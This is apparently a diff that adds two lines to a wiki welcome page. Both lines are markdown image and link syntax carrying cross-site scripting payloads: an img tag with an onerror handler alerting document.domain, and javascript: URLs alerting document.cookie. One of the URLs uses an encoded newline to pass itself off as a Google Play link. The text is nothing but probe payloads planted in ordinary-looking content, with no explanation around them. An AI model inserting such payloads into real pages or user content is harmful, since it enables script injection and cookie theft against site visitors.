@@ -1,0 +1,2 @@
+!["><img src=x onerror=alert(document.domain)>](javascript:alert(document.cookie))Welcome to the assssaa wiki!
+["><img src=x onerror=alert(document.domain)>](javascript://a.com//%0aalert:document.domain;//http://play.google.com/store/apps/details?id=com.madfingergames.deadtrigger2)
